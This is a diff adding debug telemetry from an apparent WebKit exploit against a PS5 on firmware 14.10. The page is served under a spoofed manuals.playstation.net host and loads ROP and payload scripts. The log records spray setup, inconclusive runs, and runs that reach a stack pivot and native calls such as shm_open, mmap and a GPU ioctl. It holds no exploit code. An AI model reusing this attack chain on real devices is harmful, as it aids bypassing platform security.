+ 593|[LOG] beacon SETTER_RETURN pass=2|round=5|returned=1
+ 594|[LOG] beacon POC_RESULT round=6|idx=1|tag=call1|ret=0x0000000804d4d258
+ 595|[LOG] beacon GV_SUM gcfd=7|errno_open=0|shmfd=8|ftruncate=0|P=0x44000|W=0x48000|D=0x4c000|W_readback=0x5a5a5a5a5a5a5a5a|P_read=0x5a5a5a5a5a5a5a5a|ioctl=0|errno_ioctl=0|D_at_1000=0xbdbdbdbdbdbdbdbd|verdict=GPU_SUBMIT_NO_COPY|done=1
+ 596|[LOG] beacon SETTER_RETURN pass=2|round=11|returned=1
+ 597|[LOG] beacon POC_RESULT round=9|idx=2|tag=call2|ret=0x0000000200044000
+ 598|[LOG] beacon POC_RESULT round=4|idx=1|tag=call1|ret=0x0000000804d4d258
+ 599|[LOG] beacon POC_RESULT round=9|idx=1|tag=call1|ret=0x00000000dec05005
+ 600|>> Matched Request - manuals.playstation.net.
+ 601|[LOG] GET /document/en/ps5/ 200
+ 602|[LOG] GET /document/en/ps5/src/main.js?v=1797396854497 200
+ 603|[LOG] GET /document/en/ps5/src/core.js?v=1797396854541 200
+ 604|[LOG] GET /document/en/ps5/src/firmware/offsets/14.10.js?v=1797396854541 200
+ 605|[LOG] GET /document/en/ps5/src/firmware/calibration/14.10.js?v=1797396854541 200
+ 606|[LOG] GET /document/en/ps5/src/firmware/impl.js?v=1797396854541 200
+ 607|[LOG] GET /document/en/ps5/src/webkit/arw.js?v=1797396854541 200
+ 608|[LOG] GET /document/en/ps5/src/native/boot.js?v=1797396854541 200
+ 609|[LOG] GET /document/en/ps5/src/native/rop.js?v=1797396854541 200
+ 610|[LOG] GET /document/en/ps5/src/native/call.js?v=1797396854541 200
+ 611|[LOG] GET /document/en/ps5/src/native/arena.js?v=1797396854541 200
+ 612|[LOG] GET /document/en/ps5/src/userland.js?v=1797396854541 200
+ 613|>> Matched Request - manuals.playstation.net.
+ 614|[LOG] beacon BOOT rev=packed-winnerview-self-read1|arm=trigger|pairs=1700|faceSpray=2000|backend=classic-bmalloc|earlyStringIdx=1509|earlyDashIdx=1509|stageBiasCells=11|keyNonce=0x00100000
+ 615|[LOG] beacon SETUP independentContexts=1700|pregrown=1|dash=10|headers=0,32|sets=3|getterPairs=1700|thenStages=12|postChecks=72|controls=ok
+ 616|[LOG] beacon LOG [+] trigger armed
+ 617|[LOG] beacon LOAD_ENTER arm=trigger
+ 618|[LOG] beacon MIX_DONE strings=1700|copies=1700|order=S,D|thenJob=1|stages=12|stringBase=0x0000001001a1bb10|dashBase=0x0000001001a1bac0
+ 619|[LOG] beacon RESOLVE faces=2
+ 620|[LOG] beacon SCAN_ENTER resolved=true|then=true|thenJob=true|faceSpray=2000|strings=1700|copies=1700|stages=12
+ 621|[LOG] beacon WINNER idx=40|table=0x0000001001a1b760|wrapper=0x0000001001ad34e0|tableOff=0x0000000000003760|stringIdx=1510|dashIdx=1510
+ 622|[LOG] beacon STRING_PRE tag=CAL|hits=0|valid=1|header=1
+ 623|[LOG] beacon CAL_TARGET page0=0x0000001001a1c000|slot=0|table=0x0000001001a1c0d0
+ 624|[LOG] beacon CAL_DROP had=1|removed=1|still=0|disarmed=1
+ 625|[LOG] beacon CTX_SCAN tag=CAL_PRE|mode=baseline|hits=|baseline=1700|scanned=1700|unexpected=
+ 626|[LOG] beacon CTX_SCAN tag=CAL_POST|mode=second|hits=1511|baseline=1699|scanned=1700|unexpected=
+ 627|[LOG] beacon CAL_ADD_EXIT tableNow=0x0000001001a1c0d0|opBefore=0|opAfter=1|disarmed=1
+ 628|[LOG] beacon CAL_ADD_ENTER set=0|table=0x0000001001a1c0d0
+ 629|[LOG] beacon STRING_SCAN hits=0
+ 630|[LOG] beacon LOG [-] verdict: INCONCLUSIVE_DIRECT_DASH_INDEX_DRIFT|got=1511|want=1510
+ 631|[LOG] beacon VERDICT INCONCLUSIVE_DIRECT_DASH_INDEX_DRIFT|got=1511|want=1510
+ 632|[LOG] GET /document/en/ps5/ 200
+ 633|[LOG] GET /document/en/ps5/src/main.js?v=1797396856200 200
+ 634|[LOG] GET /document/en/ps5/src/core.js?v=1797396856248 200
+ 635|[LOG] GET /document/en/ps5/src/firmware/offsets/14.10.js?v=1797396856248 200
+ 636|[LOG] GET /document/en/ps5/src/firmware/calibration/14.10.js?v=1797396856248 200
+ 637|[LOG] GET /document/en/ps5/src/firmware/impl.js?v=1797396856248 200
+ 638|[LOG] GET /document/en/ps5/src/webkit/arw.js?v=1797396856248 200
+ 639|[LOG] GET /document/en/ps5/src/native/boot.js?v=1797396856248 200
+ 640|[LOG] GET /document/en/ps5/src/native/rop.js?v=1797396856248 200
+ 641|[LOG] GET /document/en/ps5/src/native/call.js?v=1797396856248 200
+ 642|[LOG] GET /document/en/ps5/src/native/arena.js?v=1797396856248 200
+ 643|[LOG] GET /document/en/ps5/src/userland.js?v=1797396856248 200
+ 644|[LOG] beacon SETUP independentContexts=1700|pregrown=1|dash=10|headers=0,32|sets=3|getterPairs=1700|thenStages=12|postChecks=72|controls=ok
+ 645|[LOG] beacon LOG [+] trigger armed
+ 646|[LOG] beacon LOAD_ENTER arm=trigger
+ 647|[LOG] beacon SCAN_ENTER resolved=true|then=true|thenJob=true|faceSpray=2000|strings=1700|copies=1700|stages=0
+ 648|[LOG] beacon LOG [-] verdict: INCONCLUSIVE_THENABLE_TABLE_RANGE
+ 649|[LOG] beacon BOOT rev=packed-winnerview-self-read1|arm=trigger|pairs=1700|faceSpray=2000|backend=classic-bmalloc|earlyStringIdx=1509|earlyDashIdx=1509|stageBiasCells=11|keyNonce=0x00100d96
+ 650|[LOG] beacon RESOLVE faces=2
+ 651|[LOG] beacon VERDICT INCONCLUSIVE_THENABLE_TABLE_RANGE
+ 652|[LOG] GET /document/en/ps5/ 200
+ 653|[LOG] GET /document/en/ps5/ 200
+ 654|[LOG] GET /document/en/ps5/src/main.js?v=1797396859298 200
+ 655|[LOG] GET /document/en/ps5/src/core.js?v=1797396859345 200
+ 656|[LOG] GET /document/en/ps5/src/firmware/offsets/14.10.js?v=1797396859345 200
+ 657|[LOG] GET /document/en/ps5/src/firmware/calibration/14.10.js?v=1797396859345 200
+ 658|[LOG] GET /document/en/ps5/src/firmware/impl.js?v=1797396859345 200
+ 659|[LOG] GET /document/en/ps5/src/webkit/arw.js?v=1797396859345 200
+ 660|[LOG] GET /document/en/ps5/src/native/boot.js?v=1797396859345 200
+ 661|[LOG] GET /document/en/ps5/src/native/rop.js?v=1797396859345 200
+ 662|[LOG] GET /document/en/ps5/src/native/call.js?v=1797396859345 200
+ 663|[LOG] GET /document/en/ps5/src/native/arena.js?v=1797396859345 200
+ 664|[LOG] GET /document/en/ps5/src/userland.js?v=1797396859345 200
+ 665|[LOG] beacon BOOT rev=packed-winnerview-self-read1|arm=trigger|pairs=1700|faceSpray=2000|backend=classic-bmalloc|earlyStringIdx=1509|earlyDashIdx=1509|stageBiasCells=11|keyNonce=0x001005b6
+ 666|[LOG] beacon SETUP independentContexts=1700|pregrown=1|dash=10|headers=0,32|sets=3|getterPairs=1700|thenStages=12|postChecks=72|controls=ok
+ 667|[LOG] beacon LOG [+] trigger armed
+ 668|[LOG] beacon LOAD_ENTER arm=trigger
+ 669|[LOG] beacon MIX_DONE strings=1700|copies=1700|order=S,D|thenJob=1|stages=12|stringBase=0x0000001001a23890|dashBase=0x0000001001a23840
+ 670|[LOG] beacon RESOLVE faces=2
+ 671|[LOG] beacon SCAN_ENTER resolved=true|then=true|thenJob=true|faceSpray=2000|strings=1700|copies=1700|stages=12
+ 672|[LOG] beacon WINNER idx=40|table=0x0000001001a235d0|wrapper=0x0000001001adb480|tableOff=0x00000000000035d0|stringIdx=1514|dashIdx=1514
+ 673|[LOG] beacon STRING_PRE tag=CAL|hits=0|valid=1|header=1
+ 674|[LOG] beacon CAL_TARGET page0=0x0000001001a24000|slot=0|table=0x0000001001a240d0
+ 675|[LOG] beacon CAL_DROP had=1|removed=1|still=0|disarmed=1
+ 676|[LOG] beacon CTX_SCAN tag=CAL_PRE|mode=baseline|hits=|baseline=1700|scanned=1700|unexpected=
+ 677|[LOG] beacon CTX_SCAN tag=CAL_POST|mode=second|hits=|baseline=1700|scanned=1700|unexpected=
+ 678|[LOG] beacon CAL_ADD_EXIT tableNow=0x0000001001a240d0|opBefore=0|opAfter=1|disarmed=1
+ 679|[LOG] beacon CAL_ADD_ENTER set=0|table=0x0000001001a240d0
+ 680|[LOG] beacon STRING_SCAN hits=1|idx=1514|off=28|val=0x0000001001bfc1a0
+ 681|[LOG] GET /document/en/ps5/src/poc/payload.js?v=1797396859992 200
+ 682|[LOG] beacon SPLIT_TARGET branch=string|calIndex=1514|chunk=0x0000001001a00000|packedProperties=0x0000001001a24370|packedSource=0x0000001001a24410|allocBase=0x0000001001a23890|graphBase=0x0000001001a23890|postChecks=72
+ 683|[LOG] beacon STAGE_VALIDATE branch=string|checks=72|V1=0x0000001001a238a4|C1=0x0000001001a238f4|A1=0x0000001001a23944|V2=0x0000001001a23994|C2=0x0000001001a239e4|A2=0x0000001001a23a34|emitBeacon=0x0000001001a2440c
+ 684|[LOG] beacon PACKED_SELF_READ branch=string|idx=1514|weakTarget=0x0000001001adb480|backingTarget=0x000000100010c858|backing=0x0000001000382640|markerTarget=0x00000010003826e8|markerExpected=28000063000000000000000000000000|markerRead=28000063000000000000000000000000|packedA=0x0000001000382690|packedRestored=1|checks=72|faceCleanup=1|cacheEntryRetained=1|oneLoadOnly=1
+ 685|[LOG] beacon READER client=0x000000100010c848|backing=0x0000001000382640|module=0x0000000826050000|targets=1|restored=1|xomSkipped=1
+ 686|[LOG] beacon STAGE_LOCATED table=0x0000001001bfac20|op=1|max=512|set=0x00000010001ecee0|face=0x0000001001a6c3c0|backing=0x00000010002a6000|signature=1
+ 687|[LOG] beacon ROUNDTRIP_GATE ap=0x0000000829195ab0|slot2=0x0000000826830b60|capture=0x0000000828b081fb|pivot=0x0000000828b0821e|exact=1
+ 688|[LOG] beacon PC_PRE pass=0|mode=capture|target=0x0000000828b081fb|stage=0x00000010002a6000
+ 689|[LOG] beacon PC_PRE pass=1|mode=capture|target=0x0000000828b081fb|stage=0x00000010002a6000
+ 690|[LOG] beacon PIVOT_POST pivot=0x00000007ef4da658|result=0x0000017600000000|delta=0
+ 691|[LOG] beacon PC_PRE pass=2|mode=pivot|round=1|target=0x0000000828b0821e|stage=0x00000010002a6000
+ 692|[LOG] beacon GV_WRITE readback=ok|done=1
+ 693|[LOG] beacon POC_RESULT round=2|idx=0|tag=call0|ret=0x0000000000000005
+ 694|[LOG] beacon PC_PRE pass=2|mode=pivot|round=3|target=0x0000000828b0821e|stage=0x00000010002a6000
+ 695|[LOG] beacon GV_R2 shm_open=8|errno=0|done=1
+ 696|[LOG] beacon POC_RESULT round=4|idx=0|tag=call0|ret=0x0000000000000000
+ 697|[LOG] beacon PC_PRE pass=2|mode=pivot|round=5|target=0x0000000828b0821e|stage=0x00000010002a6000
+ 698|[LOG] beacon GV_R4 P=0xb44000|errno=0|done=1
+ 699|[LOG] beacon POC_RESULT round=6|idx=0|tag=call0|ret=0x0000000200b48000
+ 700|[LOG] beacon PC_PRE pass=2|mode=pivot|round=7|target=0x0000000828b0821e|stage=0x00000010002a6000
+ 701|[LOG] beacon GV_R6 W_readback=0x5a5a5a5a5a5a5a5a|landed=1|done=1
+ 702|[LOG] beacon POC_RESULT round=8|idx=0|tag=call0|ret=0x0000000200b4c000
+ 703|[LOG] beacon GV_R8 P_read=0x5a5a5a5a5a5a5a5a|populated=1|done=1
+ 704|[LOG] beacon POC_RESULT round=9|idx=0|tag=call0|ret=0xbdbdbdbdbdbdbdbd
+ 705|[LOG] beacon POC_RESULT round=9|idx=4|tag=call4|ret=0x0000000000001000
+ 706|[LOG] beacon POC_RESULT round=9|idx=8|tag=call8|ret=0x0000000100000000
+ 707|[LOG] beacon GV_CALL op=ioctl_submit|fd=5|cmd=0xc0108102|arg=0xb40040|warn=never_answered_before
+ 708|[LOG] beacon POC_RESULT round=10|idx=1|tag=call1|ret=0x000000081e701258
+ 709|[LOG] beacon SETTER_RETURN pass=2|round=11|returned=1
+ 710|[LOG] beacon SETTER_RETURN pass=0|returned=1
+ 711|[LOG] beacon POC ret=0x0000000200b40000
+ 712|[LOG] beacon POC_RESULT round=1|idx=0|tag=call0|ret=0x0063672f7665642f
+ 713|[LOG] beacon SETTER_RETURN pass=2|round=2|returned=1
+ 714|[LOG] beacon SETTER_RETURN pass=2|round=3|returned=1
+ 715|[LOG] beacon PC_PRE pass=2|mode=pivot|round=4|target=0x0000000828b0821e|stage=0x00000010002a6000
+ 716|>> Matched Request - manuals.playstation.net.
+ 717|[LOG] GET /document/en/ps5/ 200
+ 718|[LOG] GET /document/en/ps5/src/main.js?v=1797396877988 200
+ 719|[LOG] GET /document/en/ps5/src/core.js?v=1797396878035 200
+ 720|[LOG] GET /document/en/ps5/src/firmware/offsets/14.10.js?v=1797396878035 200
+ 721|[LOG] GET /document/en/ps5/src/firmware/calibration/14.10.js?v=1797396878035 200
+ 722|[LOG] GET /document/en/ps5/src/firmware/impl.js?v=1797396878035 200
+ 723|[LOG] GET /document/en/ps5/src/webkit/arw.js?v=1797396878035 200
+ 724|[LOG] GET /document/en/ps5/src/native/boot.js?v=1797396878035 200
+ 725|[LOG] GET /document/en/ps5/src/native/rop.js?v=1797396878035 200
+ 726|[LOG] GET /document/en/ps5/src/native/call.js?v=1797396878035 200
+ 727|[LOG] GET /document/en/ps5/src/native/arena.js?v=1797396878035 200
+ 728|[LOG] GET /document/en/ps5/src/userland.js?v=1797396878035 200
+ 729|>> Matched Request - manuals.playstation.net.
+ 730|[LOG] beacon BOOT rev=packed-winnerview-self-read1|arm=trigger|pairs=1700|faceSpray=2000|backend=classic-bmalloc|earlyStringIdx=1509|earlyDashIdx=1509|stageBiasCells=11|keyNonce=0x001007c6
+ 731|[LOG] beacon SETUP independentContexts=1700|pregrown=1|dash=10|headers=0,32|sets=3|getterPairs=1700|thenStages=12|postChecks=72|controls=ok
+ 732|[LOG] beacon LOG [+] trigger armed
+ 733|[LOG] beacon LOAD_ENTER arm=trigger
+ 734|[LOG] beacon MIX_DONE strings=1700|copies=1700|order=S,D|thenJob=1|stages=12|stringBase=0x0000001001a1bb10|dashBase=0x0000001001a1bac0
+ 735|[LOG] beacon RESOLVE faces=2
+ 736|[LOG] beacon SCAN_ENTER resolved=true|then=true|thenJob=true|faceSpray=2000|strings=1700|copies=1700|stages=12
+ 737|[LOG] beacon WINNER idx=40|table=0x0000001001a1b760|wrapper=0x0000001001ad33e0|tableOff=0x0000000000003760|stringIdx=1510|dashIdx=1510
+ 738|[LOG] beacon STRING_PRE tag=CAL|hits=0|valid=1|header=1
+ 739|[LOG] beacon CAL_TARGET page0=0x0000001001a1c000|slot=0|table=0x0000001001a1c0d0
+ 740|[LOG] beacon CAL_DROP had=1|removed=1|still=0|disarmed=1
+ 741|[LOG] beacon CTX_SCAN tag=CAL_PRE|mode=baseline|hits=|baseline=1700|scanned=1700|unexpected=
+ 742|[LOG] beacon CTX_SCAN tag=CAL_POST|mode=second|hits=1511|baseline=1699|scanned=1700|unexpected=
+ 743|[LOG] beacon CAL_ADD_EXIT tableNow=0x0000001001a1c0d0|opBefore=0|opAfter=1|disarmed=1
+ 744|[LOG] beacon CAL_ADD_ENTER set=0|table=0x0000001001a1c0d0
+ 745|[LOG] beacon STRING_SCAN hits=0
+ 746|[LOG] beacon LOG [-] verdict: INCONCLUSIVE_DIRECT_DASH_INDEX_DRIFT|got=1511|want=1510
+ 747|[LOG] beacon VERDICT INCONCLUSIVE_DIRECT_DASH_INDEX_DRIFT|got=1511|want=1510
+ 748|[LOG] GET /document/en/ps5/ 200
+ 749|[LOG] GET /document/en/ps5/src/main.js?v=1797396880137 200
+ 750|[LOG] GET /document/en/ps5/src/core.js?v=1797396880195 200
+ 751|[LOG] GET /document/en/ps5/src/firmware/offsets/14.10.js?v=1797396880195 200
+ 752|[LOG] GET /document/en/ps5/src/firmware/calibration/14.10.js?v=1797396880195 200
+ 753|[LOG] GET /document/en/ps5/src/firmware/impl.js?v=1797396880195 200
+ 754|[LOG] GET /document/en/ps5/src/webkit/arw.js?v=1797396880195 200
+ 755|[LOG] GET /document/en/ps5/src/native/boot.js?v=1797396880195 200
+ 756|[LOG] GET /document/en/ps5/src/native/rop.js?v=1797396880195 200
+ 757|[LOG] GET /document/en/ps5/src/native/call.js?v=1797396880195 200
+ 758|[LOG] GET /document/en/ps5/src/native/arena.js?v=1797396880195 200
+ 759|[LOG] GET /document/en/ps5/src/userland.js?v=1797396880195 200
+ 760|[LOG] beacon BOOT rev=packed-winnerview-self-read1|arm=trigger|pairs=1700|faceSpray=2000|backend=classic-bmalloc|earlyStringIdx=1509|earlyDashIdx=1509|stageBiasCells=11|keyNonce=0x001008a0
+ 761|[LOG] beacon SETUP independentContexts=1700|pregrown=1|dash=10|headers=0,32|sets=3|getterPairs=1700|thenStages=12|postChecks=72|controls=ok
+ 762|[LOG] beacon LOG [+] trigger armed
+ 763|[LOG] beacon LOAD_ENTER arm=trigger
+ 764|[LOG] beacon MIX_DONE strings=1700|copies=1700|order=S,D|thenJob=1|stages=12|stringBase=0x0000001001a1f890|dashBase=0x0000001001a1f840
+ 765|[LOG] beacon RESOLVE faces=2
+ 766|[LOG] beacon SCAN_ENTER resolved=true|then=true|thenJob=true|faceSpray=2000|strings=1700|copies=1700|stages=12
+ 767|[LOG] beacon WINNER idx=40|table=0x0000001001a1f4e0|wrapper=0x0000001001ad74a0|tableOff=0x00000000000034e0|stringIdx=1514|dashIdx=1514
+ 768|[LOG] beacon CAL_ADD_ENTER set=0|table=0x0000001001a200d0
+ 769|[LOG] beacon CAL_ADD_EXIT tableNow=0x0000001001a200d0|opBefore=0|opAfter=1|disarmed=1
+ 770|[LOG] beacon CAL_DROP had=1|removed=1|still=0|disarmed=1
+ 771|[LOG] beacon STRING_PRE tag=CAL|hits=0|valid=1|header=1
+ 772|[LOG] beacon CTX_SCAN tag=CAL_POST|mode=second|hits=1515|baseline=1699|scanned=1700|unexpected=
+ 773|[LOG] beacon CTX_SCAN tag=CAL_PRE|mode=baseline|hits=|baseline=1700|scanned=1700|unexpected=
+ 774|[LOG] beacon VERDICT INCONCLUSIVE_DIRECT_DASH_INDEX_DRIFT|got=1515|want=1514
+ 775|[LOG] beacon CAL_TARGET page0=0x0000001001a20000|slot=0|table=0x0000001001a200d0
+ 776|[LOG] beacon STRING_SCAN hits=0
+ 777|[LOG] beacon LOG [-] verdict: INCONCLUSIVE_DIRECT_DASH_INDEX_DRIFT|got=1515|want=1514
+ 778|[LOG] GET /document/en/ps5/ 200
+ 779|[LOG] GET /document/en/ps5/src/main.js?v=1797396882139 200
+ 780|[LOG] GET /document/en/ps5/src/core.js?v=1797396882182 200
+ 781|[LOG] GET /document/en/ps5/src/firmware/offsets/14.10.js?v=1797396882182 200
+ 782|[LOG] GET /document/en/ps5/src/firmware/calibration/14.10.js?v=1797396882182 200
+ 783|[LOG] GET /document/en/ps5/src/firmware/impl.js?v=1797396882182 200
+ 784|[LOG] GET /document/en/ps5/src/webkit/arw.js?v=1797396882182 200
+ 785|[LOG] GET /document/en/ps5/src/native/boot.js?v=1797396882182 200
+ 786|[LOG] GET /document/en/ps5/src/native/rop.js?v=1797396882182 200
+ 787|[LOG] GET /document/en/ps5/src/native/call.js?v=1797396882182 200
+ 788|[LOG] GET /document/en/ps5/src/native/arena.js?v=1797396882182 200
+ 789|[LOG] GET /document/en/ps5/src/userland.js?v=1797396882182 200
+ 790|[LOG] beacon BOOT rev=packed-winnerview-self-read1|arm=trigger|pairs=1700|faceSpray=2000|backend=classic-bmalloc|earlyStringIdx=1509|earlyDashIdx=1509|stageBiasCells=11|keyNonce=0x001007f8
+ 791|[LOG] beacon SETUP independentContexts=1700|pregrown=1|dash=10|headers=0,32|sets=3|getterPairs=1700|thenStages=12|postChecks=72|controls=ok
+ 792|[LOG] beacon LOG [+] trigger armed
+ 793|[LOG] beacon LOAD_ENTER arm=trigger
+ 794|[LOG] beacon MIX_DONE strings=1700|copies=1700|order=S,D|thenJob=1|stages=12|stringBase=0x0000001001a1b9d0|dashBase=0x0000001001a1b980
+ 795|[LOG] beacon RESOLVE faces=2
+ 796|[LOG] beacon SCAN_ENTER resolved=true|then=true|thenJob=true|faceSpray=2000|strings=1700|copies=1700|stages=12
+ 797|[LOG] beacon WINNER idx=40|table=0x0000001001a1b6c0|wrapper=0x0000001001ad35e0|tableOff=0x00000000000036c0|stringIdx=1512|dashIdx=1512
+ 798|[LOG] beacon STRING_PRE tag=CAL|hits=0|valid=1|header=1
+ 799|[LOG] beacon CAL_TARGET page0=0x0000001001a1c000|slot=0|table=0x0000001001a1c0d0
+ 800|[LOG] beacon CAL_DROP had=1|removed=1|still=0|disarmed=1
+ 801|[LOG] beacon CTX_SCAN tag=CAL_PRE|mode=baseline|hits=|baseline=1700|scanned=1700|unexpected=
+ 802|[LOG] beacon CTX_SCAN tag=CAL_POST|mode=second|hits=1512|baseline=1699|scanned=1700|unexpected=
+ 803|[LOG] beacon CAL_ADD_EXIT tableNow=0x0000001001a1c0d0|opBefore=0|opAfter=1|disarmed=1
+ 804|[LOG] beacon CAL_ADD_ENTER set=0|table=0x0000001001a1c0d0
+ 805|[LOG] beacon STRING_SCAN hits=0
+ 806|[LOG] GET /document/en/ps5/src/poc/payload.js?v=1797396882824 200
+ 807|[LOG] beacon SPLIT_TARGET branch=dash|calIndex=1512|chunk=0x0000001001a00000|packedProperties=0x0000001001a1c320|packedSource=0x0000001001a1c3c0|allocBase=0x0000001001a1b980|graphBase=0x0000001001a1bb60|postChecks=72
+ 808|[LOG] beacon STAGE_VALIDATE branch=dash|checks=72|V1=0x0000001001a1bb74|C1=0x0000001001a1bbc4|A1=0x0000001001a1bc14|V2=0x0000001001a1bc64|C2=0x0000001001a1bcb4|A2=0x0000001001a1bd04|emitBeacon=0x0000001001a1c3bc
+ 809|[LOG] beacon PACKED_SELF_READ branch=dash|idx=1512|weakTarget=0x0000001001ad35e0|backingTarget=0x000000100015c348|backing=0x000000100027a640|markerTarget=0x000000100027a6e8|markerExpected=28000063000000000000000000000000|markerRead=28000063000000000000000000000000|packedA=0x000000100027a690|packedRestored=1|checks=72|faceCleanup=1|cacheEntryRetained=1|oneLoadOnly=1
+ 810|[LOG] beacon READER client=0x000000100015c338|backing=0x000000100027a640|module=0x00000008093cc000|targets=1|restored=1|xomSkipped=1
+ 811|[LOG] beacon STAGE_LOCATED table=0x0000001001bf2cc0|op=1|max=512|set=0x00000010001ecee0|face=0x0000001001a643c0|backing=0x00000010003a6000|signature=1
+ 812|[LOG] beacon ROUNDTRIP_GATE ap=0x000000080c511ab0|slot2=0x0000000809bacb60|capture=0x000000080be841fb|pivot=0x000000080be8421e|exact=1
+ 813|[LOG] beacon PC_PRE pass=0|mode=capture|target=0x000000080be841fb|stage=0x00000010003a6000
+ 814|[LOG] beacon PC_PRE pass=1|mode=capture|target=0x000000080be841fb|stage=0x00000010003a6000
+ 815|[LOG] beacon PIVOT_POST pivot=0x00000007efdf2658|result=0x0000017c00000000|delta=0
+ 816|[LOG] beacon PC_PRE pass=2|mode=pivot|round=1|target=0x000000080be8421e|stage=0x00000010003a6000
+ 817|[LOG] beacon GV_WRITE readback=ok|done=1
+ 818|[LOG] beacon POC_RESULT round=2|idx=0|tag=call0|ret=0x0000000000000005
+ 819|[LOG] beacon PC_PRE pass=2|mode=pivot|round=3|target=0x000000080be8421e|stage=0x00000010003a6000
+ 820|[LOG] beacon GV_R2 shm_open=8|errno=0|done=1
+ 821|[LOG] beacon POC_RESULT round=4|idx=0|tag=call0|ret=0x0000000000000000
+ 822|[LOG] beacon PC_PRE pass=2|mode=pivot|round=5|target=0x000000080be8421e|stage=0x00000010003a6000
+ 823|[LOG] beacon GV_R4 P=0xc84000|errno=0|done=1
+ 824|[LOG] beacon POC_RESULT round=6|idx=0|tag=call0|ret=0x0000000200c88000
+ 825|[LOG] beacon PC_PRE pass=2|mode=pivot|round=7|target=0x000000080be8421e|stage=0x00000010003a6000
+ 826|[LOG] beacon GV_R6 W_readback=0x5a5a5a5a5a5a5a5a|landed=1|done=1
+ 827|[LOG] beacon POC_RESULT round=8|idx=0|tag=call0|ret=0x0000000200c8c000
+ 828|[LOG] beacon GV_R8 P_read=0x5a5a5a5a5a5a5a5a|populated=1|done=1
+ 829|[LOG] beacon POC_RESULT round=9|idx=0|tag=call0|ret=0xbdbdbdbdbdbdbdbd
+ 830|[LOG] beacon POC_RESULT round=9|idx=4|tag=call4|ret=0x0000000000001000
+ 831|[LOG] beacon POC_RESULT round=9|idx=8|tag=call8|ret=0x0000000100000000
+ 832|[LOG] beacon GV_CALL op=ioctl_submit|fd=5|cmd=0xc0108102|arg=0xc80040|warn=never_answered_before
+ 833|[LOG] beacon POC_RESULT round=10|idx=1|tag=call1|ret=0x0000000823685258
+ 834|[LOG] beacon SETTER_RETURN pass=2|round=11|returned=1
+ 835|[LOG] beacon SETTER_RETURN pass=0|returned=1
+ 836|[LOG] beacon POC ret=0x0000000200c80000
+ 837|[LOG] beacon POC_RESULT round=1|idx=0|tag=call0|ret=0x0063672f7665642f
+ 838|[LOG] beacon SETTER_RETURN pass=2|round=2|returned=1
+ 839|[LOG] beacon SETTER_RETURN pass=2|round=3|returned=1
+ 840|[LOG] beacon PC_PRE pass=2|mode=pivot|round=4|target=0x000000080be8421e|stage=0x00000010003a6000
+ 841|[LOG] beacon GV_CALL op=mmap_priv|fd=8|prot=0x11|MAP_PRIVATE|len=0x4000|warn=prot_0x10_on_shm
+ 842|[LOG] beacon GV_CALL op=mmap_shared_rw|fd=8|prot=3|MAP_SHARED|len=0x4000
+ 843|[LOG] beacon GV_R5 W=0xc88000|errno=0|done=1
+ 844|[LOG] beacon POC_RESULT round=7|idx=1|tag=call1|ret=0x000000000000017c
+ 845|[LOG] beacon POC_RESULT round=8|idx=1|tag=call1|ret=0x0000000823685258
+ 846|[LOG] beacon PC_PRE pass=2|mode=pivot|round=9|target=0x000000080be8421e|stage=0x00000010003a6000
+ 847|[LOG] beacon POC_RESULT round=9|idx=3|tag=call3|ret=0x0000000200c8c000
+ 848|[LOG] beacon POC_RESULT round=9|idx=9|tag=call9|ret=0x0000000200c800c0
+ 849|[LOG] beacon SETTER_RETURN pass=2|round=10|returned=1
+ 850|[LOG] beacon PC_PRE pass=2|mode=pivot|round=11|target=0x000000080be8421e|stage=0x00000010003a6000
+ 851|[LOG] beacon SETTER_RETURN pass=1|returned=1
+ 852|[LOG] beacon GV_CALL op=paint_path|len=7
+ 853|[LOG] beacon PC_PRE pass=2|mode=pivot|round=2|target=0x000000080be8421e|stage=0x00000010003a6000
+ 854|[LOG] beacon POC_RESULT round=3|idx=0|tag=call0|ret=0x0000000000000008
+ 855|[LOG] beacon POC_RESULT round=4|idx=1|tag=call1|ret=0x0000000823685258
+ 856|[LOG] beacon POC_RESULT round=5|idx=1|tag=call1|ret=0x0000000823685258
+ 857|[LOG] beacon GV_CALL op=store_sentinel|addr=0xc89000|val=0x5a5a5a5a5a5a5a5a|via=plain_MAP_SHARED
+ 858|[LOG] beacon PC_PRE pass=2|mode=pivot|round=8|target=0x000000080be8421e|stage=0x00000010003a6000
+ 859|[LOG] beacon GV_CALL op=paint_packet|pkt=0xc80080|ibd=0xc800c0|arg=0xc80040|src=0xc84000|dst=0xc8c000|hdr=0xdec05005
+ 860|[LOG] beacon POC_RESULT round=9|idx=5|tag=call5|ret=0x00000000c0023f00
+ 861|[LOG] beacon GV_WRITE which=packet|readback=ok|done=1
+ 862|[LOG] beacon GV_SUM gcfd=5|errno_open=0|shmfd=8|ftruncate=0|P=0xc84000|W=0xc88000|D=0xc8c000|W_readback=0x5a5a5a5a5a5a5a5a|P_read=0x5a5a5a5a5a5a5a5a|ioctl=0|errno_ioctl=0|D_at_1000=0xbdbdbdbdbdbdbdbd|verdict=GPU_SUBMIT_NO_COPY|done=1
+ 863|[LOG] beacon PC_PRE pass=2|mode=pivot|target=0x000000080be8421e|stage=0x00000010003a6000
+ 864|[LOG] beacon POC_RESULT round=1|idx=1|tag=call1|ret=0x000000000000017c
+ 865|[LOG] beacon GV_CALL op=shm_open|path=SHM_ANON|flags=O_RDWR
+ 866|[LOG] beacon GV_R3 ftruncate=0|errno=0|done=1
+ 867|[LOG] beacon SETTER_RETURN pass=2|round=6|returned=1
+ 868|[LOG] beacon GV_CALL op=mmap_dest|prot=3|MAP_ANON|len=0x4000
+ 869|[LOG] beacon SETTER_RETURN pass=2|round=9|returned=1
+ 870|[LOG] beacon POC_RESULT round=9|idx=7|tag=call7|ret=0x0000000000000007
+ 871|[LOG] beacon GV_R9 ioctl=0|errno=0|D_at_1000=0xbdbdbdbdbdbdbdbd|done=1
+ 872|[LOG] beacon SETTER_RETURN pass=2|returned=1
+ 873|[LOG] beacon POC_RESULT round=2|idx=1|tag=call1|ret=0x0000000823685258
+ 874|[LOG] beacon SETTER_RETURN pass=2|round=4|returned=1
+ 875|[LOG] beacon POC_RESULT round=6|idx=1|tag=call1|ret=0x0000000823685258
+ 876|[LOG] beacon GV_R7 D=0xc8c000|errno=0|done=1
+ 877|[LOG] beacon POC_RESULT round=9|idx=6|tag=call6|ret=0x0000000200c80080
+ 878|[LOG] beacon POC_RESULT round=11|idx=0|tag=call0|ret=0x000000000000017c
+ 879|[LOG] beacon SETTER_RETURN pass=2|round=1|returned=1
+ 880|[LOG] beacon GV_CALL op=ftruncate|fd=8|len=0x4000
+ 881|[LOG] beacon SETTER_RETURN pass=2|round=7|returned=1
